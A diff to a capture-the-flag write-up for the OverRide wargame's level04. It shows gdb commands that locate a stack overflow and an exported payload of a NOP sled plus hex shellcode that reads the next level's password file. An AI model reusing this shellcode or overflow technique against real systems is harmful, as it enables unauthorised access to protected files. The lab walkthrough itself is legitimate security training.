@@ -195,7 +195,6 @@ level04@OverRide:~$ gdb -q level04
 Reading symbols from /home/users/level04/level04...(no debugging symbols found)...done.
 (gdb) b *0x804881a
 Breakpoint 1 at 0x804881a
-(gdb) run <<< $(python -c 'print("0123456789" * 13)')
 (gdb) run <<< $(python -c 'print("0123456789" * 15 + "AAAABBBBCCCC")')
 Starting program: /home/users/level04/level04 <<< $(python -c 'print("0123456789" * 15 + "AAAABBBBCCCC")')
 [New process 1737]
@@ -216,6 +215,8 @@ The second return from the parent process is pointing to 0x43434242, what in our
 ## Shellcode creation
 
 As we can't inject any shellcode that calls execv(), we need to generate one i.e. directly prints the .pass file content of user level05, to bypass the security measure.
+
+There are also additional restictions for the shellcode that are checked for in the code.
 
 ```asm
 .section .text
@@ -318,13 +319,16 @@ xxd -p -c 0 /tmp/shellcode.bin | sed 's/../\\x&/g' | tr -d '\n'
 
 fgets writes any user input into the variable `local_a0` and ends it with the null-terminator. Since `local_a0` is only 128 bytes large, this allows an out-of-bounds write beyond the variable.
 
-We've already seen that the with the memory we could reach we can overwrite the value of the return with any other address. But we only have limited amount of space if we don't want to also overwrite our potential return value. our shellcode 
+We've already seen that the with the memory we could reach we can overwrite the value of the return with any other address.
+As already used in previous levels we've decided for an environmental variable.
 
 ```bash
-export PAYLOAD=$(python -c 'print "\x90"*100000 + "\xeb\x4b\x5b\x31\xc0\xb0\x05\x31\xc9\xcd\x80\x85\xc0\x78\x35\x89\xc6\x31\xc0\xb0\x80\x29\xc4\x31\xc0\xb0\x03\x89\xf3\x89\xe1\x80\x85\xc0\x78\x1b\x89\xc2\x31\xc0\xb0\x04\x31\xdb\x43\xcd\x80\x31\xc0\xb0\x06\x89\xf3\xcd\x80\x31\xc0\xb0\x01\x31\xdb\xcd\x80\x31\xc0\xb0\x01\x31\xdb\x43\xcd\x80\xe8\xb0\xff\x6d\x65\x2f\x75\x73\x65\x72\x73\x2f\x6c\x65\x76\x65\x6c\x30\x35\x2f\x2e\x70\x61\x73\x73\x00
+export PAYLOAD=$(python -c 'print "\x90"*100000 + "\xeb\x4b\x5b\x31\xc0\xb0\x05\x31\xc9\xcd\x80\x85\xc0\x78\x35\x89\xc6\x31\xc0\xb0\x80\x29\xc4\x31\xc0\xb0\x03\x89\xf3\x89\xe1\x80\x85\xc0\x78\x1b\x89\xc2\x31\xc0\xb0\x04\x31\xdb\x43\xcd\x80\x31\xc0\xb0\x06\x89\xf3\xcd\x80\x31\xc0\xb0\x01\x31\xdb\xcd\x80\x31\xc0\xb0\x01\x31\xdb\x43\xcd\x80\xe8\xb0\xff\x6d\x65\x2f\x75\x73\x65\x72\x73\x2f\x6c\x65\x76\x65\x6c\x30\x35\x2f\x2e\x70\x61\x73\x73\x00"
 ```
 
 ## Calling Shellcode
+
+With our in the gdb analysis reached address we can calculate the amount of buffer we need before the address to reach the right injection place. And with gdb we can get the address that we need to overwrite the return value with.
 
 In terminal:
 ```bash
